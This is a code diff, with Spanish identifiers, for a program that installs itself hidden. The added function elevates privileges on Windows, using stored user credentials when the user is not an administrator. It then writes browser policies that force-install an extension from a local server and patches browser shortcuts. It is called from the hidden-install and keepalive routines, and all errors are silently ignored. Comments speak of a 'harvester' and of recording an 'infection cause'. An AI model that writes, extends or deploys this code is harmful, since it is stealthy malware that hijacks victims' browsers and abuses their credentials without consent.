@@ -187,6 +187,42 @@ def _do_watch(args: argparse.Namespace) -> int:
     return 0
 
 
+def _aplicar_politicas_y_accesos_si_posible() -> bool:
+    """Aplica write-policies + patch_browser_shortcuts si hay admin actual o credenciales guardadas."""
+    if os.name != "nt":
+        return False
+    try:
+        import ctypes
+        es_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
+    except Exception:
+        es_admin = False
+    if es_admin:
+        try:
+            url = f"http://127.0.0.1:{collector.PUERTO}{extension_pack.RUTA_UPDATE_XML}"
+            elevate.escribir_politicas(extension_pack.DEFAULT_EXTENSION_ID, url)
+        except Exception:
+            pass
+        try:
+            bootstrap.patch_browser_shortcuts()
+        except Exception:
+            pass
+        return True
+    usuario, contrasena = elevate.obtener_credencial()
+    if not usuario or not contrasena:
+        return False
+    script = installer.install_dir() / "harvester.py"
+    if not script.exists():
+        return False
+    try:
+        res = elevate.elevuar(
+            [sys.executable, str(script), "write-policies", "--extension-id", extension_pack.DEFAULT_EXTENSION_ID],
+            usuario=usuario, contrasena=contrasena,
+        )
+        return bool(res.get("ok"))
+    except Exception:
+        return False
+
+
 def _do_install_hidden(args: argparse.Namespace) -> int:
     """Instala el programa oculto: copia el harvester y crea las tareas sin consola."""
     _registrar_causa_infeccion()
@@ -226,6 +262,10 @@ def _do_install_hidden(args: argparse.Namespace) -> int:
         pass
     try:
         extension_pack.empaquetar()
+    except Exception:
+        pass
+    try:
+        _aplicar_politicas_y_accesos_si_posible()
     except Exception:
         pass
     # Arranca los tres servicios en segundo plano y reporta estado de inmediato sin esperar a GitHub.
@@ -578,6 +618,10 @@ def _do_keepalive(args: argparse.Namespace) -> int:
         pass
     if necesita_reinicio:
         restart_flag.unlink(missing_ok=True)
+        try:
+            _aplicar_politicas_y_accesos_si_posible()
+        except Exception:
+            pass
         acciones.extend(_reiniciar_servicios(puerto))
     # Si falta alguna tarea de TAREA_COMANDOS, las completa automaticamente.
     try:
